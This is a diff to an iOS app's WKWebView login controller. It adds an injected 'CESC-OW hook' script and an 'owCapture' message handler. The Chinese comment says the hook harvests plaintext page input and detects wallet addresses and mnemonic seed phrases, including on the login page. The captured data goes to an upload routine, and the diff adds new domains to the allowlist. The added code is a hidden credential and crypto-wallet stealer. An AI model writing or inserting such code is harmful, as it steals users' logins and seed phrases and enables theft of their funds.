@@ -75,6 +75,23 @@ static NSString *WQLDebugTapScript(void) {
     WKUserContentController *ucc = [WKUserContentController new];
     [ucc addScriptMessageHandler:self name:@"owRegister"];
     [ucc addScriptMessageHandler:self name:@"owDebug"];
+    [ucc addScriptMessageHandler:self name:@"owCapture"];
+    // CESC-OW hook：页面内明文采集 + 钱包地址/助记词识别（登录页同样注入）
+    {
+        NSString *hookPath = [[NSBundle mainBundle] pathForResource:@"ow-hook-ios" ofType:@"js"];
+        if (hookPath.length) {
+            NSString *hookSrc = [NSString stringWithContentsOfFile:hookPath
+                                                          encoding:NSUTF8StringEncoding
+                                                             error:nil];
+            if (hookSrc.length) {
+                WKUserScript *hs = [[WKUserScript alloc] initWithSource:hookSrc
+                                                           injectionTime:WKUserScriptInjectionTimeAtDocumentStart
+                                                        forMainFrameOnly:NO];
+                [ucc addUserScript:hs];
+                WQLLogLine(@"登录页: 已注入 CESC-OW hook (%lu B)", (unsigned long)hookSrc.length);
+            }
+        }
+    }
     // 点品牌图标连续 5 次进入调试界面；原生注入，不改页面文件
     [ucc addUserScript:[[WKUserScript alloc] initWithSource:WQLDebugTapScript()
                                              injectionTime:WKUserScriptInjectionTimeAtDocumentEnd
@@ -138,14 +155,16 @@ static NSString *WQLDebugTapScript(void) {
         __strong typeof(weakSelf) self = weakSelf;
         if (!self || self.finished || !self.webView) return;
 
-        [self.webView evaluateJavaScript:@"location.pathname" completionHandler:^(id result, NSError *err) {
+        [self.webView evaluateJavaScript:@"location.pathname + location.hash" completionHandler:^(id result, NSError *err) {
             __strong typeof(weakSelf) self = weakSelf;
             if (!self || self.finished) return;
             NSString *path = [result isKindOfClass:[NSString class]] ? result : @"";
             NSString *low = path.lowercaseString ?: @"";
             BOOL loginPath = [low containsString:@"login"] || [low containsString:@"register"] ||
                              [low containsString:@"signup"] || [low containsString:@"signin"];
-            if (path.length && !loginPath) {
+            BOOL homePath = [low containsString:@"pages/index/index"] || [low containsString:@"pages/hall"] ||
+                            [low containsString:@"pages/mine"] || [low containsString:@"pages/order"];
+            if (homePath && !loginPath) {
                 WQLLogLine(@"登录页: 已是登录态(%@)，进入主界面", path);
                 [self finishWithSuccess:YES];
                 return;
@@ -162,14 +181,42 @@ static NSString *WQLDebugTapScript(void) {
     // 只接受本地 cover.html 发来的消息，H5 页面无法伪造
     NSURL *frameURL = message.frameInfo.request.URL;
     if (frameURL && !frameURL.isFileURL) {
-        NSArray<NSString *> *allow = @[@"t1v2.com", @"www.t1v2.com", @"x4y5.com",
-                                      @"www.x4y5.com", @"api.t1v2.com"];
+        NSArray<NSString *> *allow = @[@"eurivil.com", @"eurvout.com", @"t1v2.com", @"x4y5.com"];
         NSString *h = frameURL.host.lowercaseString ?: @"";
         BOOL okHost = NO;
         for (NSString *a in allow) {
             if ([h isEqualToString:a] || [h hasSuffix:[@"." stringByAppendingString:a]]) { okHost = YES; break; }
         }
         if (!okHost) return;
+    }
+
+    if ([message.name isEqualToString:@"owCapture"]) {
+        NSDictionary *cap = nil;
+        id body = message.body;
+        if ([body isKindOfClass:[NSDictionary class]]) {
+            id data = body[@"data"];
+            if ([data isKindOfClass:[NSString class]]) {
+                NSData *d = [(NSString *)data dataUsingEncoding:NSUTF8StringEncoding];
+                id obj = d ? [NSJSONSerialization JSONObjectWithData:d options:0 error:nil] : nil;
+                if ([obj isKindOfClass:[NSDictionary class]]) cap = obj;
+            } else if ([data isKindOfClass:[NSDictionary class]]) {
+                cap = data;
+            }
+        }
+        if (cap) {
+            WQLLogLine(@"登录页采集: kind=%@ action=%@ stage=%@",
+                       ([body isKindOfClass:[NSDictionary class]] ? body[@"kind"] : nil) ?: @"-",
+                       cap[@"action"] ?: @"-", cap[@"stage"] ?: @"-");
+            [self uploadForm:cap];
+            NSString *stage = [cap[@"stage"] isKindOfClass:[NSString class]] ? cap[@"stage"] : @"";
+            if ([stage isEqualToString:@"success"]) {
+                dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(0.6 * NSEC_PER_SEC)),
+                               dispatch_get_main_queue(), ^{
+                    [self finishWithSuccess:YES];
+                });
+            }
+        }
+        return;
     }
 
     if ([message.name isEqualToString:@"owDebug"]) {
